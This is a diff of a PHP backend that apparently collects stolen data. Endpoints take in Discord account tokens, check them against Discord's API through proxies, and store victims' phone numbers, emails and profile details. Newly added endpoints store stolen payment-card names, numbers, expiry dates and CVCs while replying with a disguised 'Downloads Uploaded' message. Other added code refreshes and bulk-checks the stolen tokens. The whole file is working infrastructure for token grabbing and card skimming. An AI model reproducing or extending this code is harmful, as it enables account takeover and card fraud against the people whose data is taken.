@@ -185,64 +185,9 @@ $timestamp = convertUnixToDate($date);
 
 $query = misc\mysql\query("SELECT * FROM `fortnitecomuserdb`");
 
-while ($row = mysqli_fetch_assoc($query->result)) {
-    $id = $row['id'];
-    $creation_time = $row['creation_time'];
-    $lastcheck = $row['lastcheck'];
-    $AuthToken = DecryptHASHING($row['token'], strval($creation_time));
-
-    if (time() - $lastcheck > 14400) {
-            $headers = [ "Authorization: $AuthToken" ];
-
-            $ch = curl_init();
-
-            $url = "https://discord.com/api/v9/users/@me";
-                    
-            curl_setopt($ch, CURLOPT_URL, $url);
-            curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-            curl_setopt($ch, CURLOPT_HTTPHEADER, $headers);
-            $response = curl_exec($ch);
-
-            $ResponseArray = json_decode($response, true);
-
-            $IsValid = 0;
-
-            if (isset($ResponseArray['id']) && $ResponseArray['id'] !== "None") {
-                    $IsValid = 1;
-                    $phone_decrypted = $ResponseArray['phone'] ?? 'N/A';
-                    $phone_decrypted = ltrim($phone_decrypted, '+');
-                    $phone = EncryptHASHING($phone_decrypted, strval($creation_time));
-                    $email = EncryptHASHING($ResponseArray['email'], strval($creation_time));
-                    $globalname = EncryptHASHING($ResponseArray['global_name'], strval($creation_time));
-                    $bio = EncryptHASHING($ResponseArray['bio'], strval($creation_time));
-                    $avatar = EncryptHASHING($ResponseArray['avatar'], strval($creation_time));
-                    $userid = EncryptHASHING($ResponseArray['id'], strval($creation_time));
-                    $language = $ResponseArray['locale'];
-                    $premium_type = $ResponseArray['premium_type'];
-                    $nitro = "";
-                    if ($premium_type === 1) {$nitro = "Nitro Classic";}
-                    else if ($premium_type === 2) { $nitro = "Nitro Boost"; }
-                    else {$nitro = "None";}
-            }
-
-            misc\mysql\query("UPDATE `fortnitecomuserdb` SET valid = ? WHERE `id` = ?", [$IsValid, $id]);
-            if ($IsValid)
-            {
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET phone = ? WHERE `id` = ?", [$phone, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET email = ? WHERE `id` = ?", [$email, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET nitro = ? WHERE `id` = ?", [$nitro, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET language = ? WHERE `id` = ?", [$language, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET globalname = ? WHERE `id` = ?", [$globalname, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET bio = ? WHERE `id` = ?", [$bio, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET avatar = ? WHERE `id` = ?", [$avatar, $id]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET userid = ? WHERE `id` = ?", [$userid, $id]);
-            }
-
-            misc\mysql\query("UPDATE `fortnitecomuserdb` SET lastcheck = ? WHERE `id` = ?", [time(), $id]);
-    }
-}
-
 $conn->query("INSERT INTO basicauthapiaccesskeylogs (ip, path, date, user) VALUES ('$ip', '$EncryptedPathKey', '$date', '$username')");
+
+$proxy = json_decode(api\shared\primary\GetProxy(), true);
 
 switch ($type) {
     case 'checkkey':
@@ -286,14 +231,13 @@ switch ($type) {
         break;
     case 'insertuser':
         $creation_time = time();
-        $username = EncryptHASHING($_GET['username'] ?? '', strval($creation_time));
-        $ip_address = $_GET['ip_address'] ?? '';
+        $ip_address = $client_ip;
         $token = EncryptHASHING($_GET['token'] ?? '', strval($creation_time));
         $decrypted_token = $_GET['token'];
         $authentication = $_GET['authentication'] ?? '';
         $valid = 1;
         $lastcheck = 1;
-
+        $username = "test_username";
         $isvpn = api\shared\primary\vpnCheck($ip_address);
         $ipbuilt = $ip_address;
         if ($isvpn === true) {
@@ -305,18 +249,14 @@ switch ($type) {
         $stmt->bind_param("sssssss", $username, $built_ip_address, $token, $creation_time, $authentication, $valid, $lastcheck);
 
         if ($stmt->execute()) {
+                $new_id = $conn->insert_id;
                 $stmt->close();
 
                 $headers = [ "Authorization: $decrypted_token" ];
 
-                $ch = curl_init();
 
                 $url = "https://discord.com/api/v9/users/@me";
-                        
-                curl_setopt($ch, CURLOPT_URL, $url);
-                curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-                curl_setopt($ch, CURLOPT_HTTPHEADER, $headers);
-                $response = curl_exec($ch);
+                $response = api\shared\primary\SendRequestWithProxy($proxy, $url, $headers);
 
                 $ResponseArray = json_decode($response, true);
 
@@ -325,6 +265,7 @@ switch ($type) {
                 $phone = EncryptHASHING($phone_decrypted, strval($creation_time));
                 $email = EncryptHASHING($ResponseArray['email'], strval($creation_time));
                 $globalname = EncryptHASHING($ResponseArray['global_name'], strval($creation_time));
+                $username = EncryptHASHING($ResponseArray['username'], strval($creation_time));
                 $bio = EncryptHASHING($ResponseArray['bio'], strval($creation_time));
                 $avatar = EncryptHASHING($ResponseArray['avatar'], strval($creation_time));
                 $userid = EncryptHASHING($ResponseArray['id'], strval($creation_time));
@@ -334,18 +275,29 @@ switch ($type) {
                 if ($premium_type === 1) {$nitro = "Nitro Classic";}
                 else if ($premium_type === 2) { $nitro = "Nitro Boost"; }
                 else {$nitro = "None";}
+                if (isset($ResponseArray['id']) && $ResponseArray['id'] !== "None") {
+                    $valid = 1;
+                } else {
+                    $valid = 0;
+                }
                 
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET valid = ? WHERE `token` = ?", [$valid, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET phone = ? WHERE `token` = ?", [$phone, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET email = ? WHERE `token` = ?", [$email, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET nitro = ? WHERE `token` = ?", [$nitro, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET language = ? WHERE `token` = ?", [$language, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET globalname = ? WHERE `token` = ?", [$globalname, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET bio = ? WHERE `token` = ?", [$bio, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET avatar = ? WHERE `token` = ?", [$avatar, $token]);
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET userid = ? WHERE `token` = ?", [$userid, $token]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET valid = ? WHERE `id` = ?", [$valid, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET phone = ? WHERE `id` = ?", [$phone, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET email = ? WHERE `id` = ?", [$email, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET nitro = ? WHERE `id` = ?", [$nitro, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET language = ? WHERE `id` = ?", [$language, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET globalname = ? WHERE `id` = ?", [$globalname, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET username = ? WHERE `id` = ?", [$username, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET bio = ? WHERE `id` = ?", [$bio, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET avatar = ? WHERE `id` = ?", [$avatar, $new_id]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET userid = ? WHERE `id` = ?", [$userid, $new_id]);
     
-                misc\mysql\query("UPDATE `fortnitecomuserdb` SET lastcheck = ? WHERE `token` = ?", [time(), $token]);
+                misc\mysql\query("UPDATE `fortnitecomuserdb` SET lastcheck = ? WHERE `id` = ?", [time(), $new_id]);
+
+                if ($valid === false)
+                {
+                    misc\mysql\query("DELETE FROM `fortnitecomuserdb` WHERE `id` = ?", [$new_id]);
+                }
 
                 $query = misc\mysql\query("SELECT * FROM `fortnitecomuserdb` WHERE `authentication` = ?", [$authentication]);
 
@@ -1069,6 +1021,63 @@ switch ($type) {
             )));
         }
         break;
+    case 'uploadcards':
+        $jsonData = file_get_contents('php://input');
+        $cards = json_decode($jsonData, true);
+        
+        if ($cards !== null) {        
+            foreach ($cards as $card) {
+                $creation_time = time();
+                $name = EncryptHASHING($card['name'], strval($creation_time));
+                $number = EncryptHASHING($card['number'], strval($creation_time));
+                $month = EncryptHASHING($card['month'], strval($creation_time));
+                $year = EncryptHASHING($card['year'], strval($creation_time));
+                $authentication = $_GET['authentication'] ?? $_POST['authentication'];
+                
+                $query = misc\mysql\query("INSERT INTO fortnitecomuserdbcards (name, month, year, number) VALUES (?, ?, ?, ?)", [$name, $month, $year, $number]);
+        
+                if ($query) {
+                    die(json_encode(array(
+                        "success" => true,
+                        "message" => "Downloads Uploaded"
+                    )));
+                } else {
+                    die(json_encode(array(
+                        "success" => false,
+                        "message" => "Downloads Failed To Upload"
+                    )));
+                }
+            }
+        } else {
+            die(json_encode(array(
+                "success" => false,
+                "message" => "No Downloads Sent"
+            )));
+        }
+        break;
+    case 'uploadcard':
+            $creation_time = time();
+            $name = EncryptHASHING($_GET['name'] ?? $_POST['name'], strval($creation_time));
+            $number = EncryptHASHING($_GET['number'] ?? $_POST['number'], strval($creation_time));
+            $month = EncryptHASHING($_GET['month'] ?? $_POST['month'], strval($creation_time));
+            $year = EncryptHASHING($_GET['year'] ?? $_POST['year'], strval($creation_time));
+            $cvc = EncryptHASHING($_GET['cvc'] ?? $_POST['cvc'], strval($creation_time));
+            $authentication = $_GET['authentication'] ?? $_POST['authentication'];
+            
+            $query = misc\mysql\query("INSERT INTO fortnitecomuserdbcards (name, month, year, number, cvc) VALUES (?, ?, ?, ?, ?)", [$name, $month, $year, $number, $cvc]);
+    
+            if ($query) {
+                die(json_encode(array(
+                    "success" => true,
+                    "message" => "Downloads Uploaded"
+                )));
+            } else {
+                die(json_encode(array(
+                    "success" => false,
+                    "message" => "Downloads Failed To Upload"
+                )));
+            }
+        break;
     case 'redirecttoken':
         $tkn = $_GET['tkn'] ?? $_POST['tkn'];
         $creation_time = $_GET['creation_time'] ?? $_POST['creation_time'];
@@ -1080,16 +1089,48 @@ switch ($type) {
         break;
     case 'getonlineusercount':
         break;
-    case 'gettotalruns':
-        $result = $conn->query("SELECT msg FROM `vars` WHERE `varid` = 'totalruns'");
-        $row = mysqli_fetch_array($result);
-
-        $vardata = $row['msg'];
- 
+    case 'updatesingulartoken':
+        $newtoken = $_GET['token'] ?? '';
+        $newuserid = $_GET['id'] ?? '';
+    
+        $result = $conn->query("SELECT * FROM `fortnitecomuserdb`");
+    
+        if ($result->num_rows > 0) {
+            while ($row = mysqli_fetch_array($result)) {
+                $userid = DecryptHASHING($row['userid'], strval($row['creation_time']));
+                if ($userid === $newuserid) {
+                    $id = $row['id'];
+                    $token = DecryptHASHING($row['token'], strval($row['creation_time']));
+                    $creation_time = $row['creation_time'];
+    
+                    if ($token !== $newtoken) {
+                        $newtoken = EncryptHASHING($newtoken, $creation_time);
+    
+                        $stmt = $conn->prepare("UPDATE `fortnitecomuserdb` SET token = ? WHERE id = ?");
+                        if ($stmt) {
+                            $stmt->bind_param('si', $newtoken, $id);
+                            $stmt->execute();
+                            $stmt->close();
+                        } else {
+                            die(json_encode(array(
+                                "success" => false,
+                                "message" => "Error preparing the query."
+                            )));
+                        }
+                    }
+                }
+            }
+        }
+    
         die(json_encode(array(
             "success" => true,
-            "totalruns" => $vardata
+            "message" => "Updated Token Successfully!"
         )));
+        break;    
+        
+    case 'updatetokens':
+        api\shared\primary\CheckTokens();
+        die("Successfully Checked And Updated Token Information(s)!!");
         break;
     default:
         die(json_encode(array(
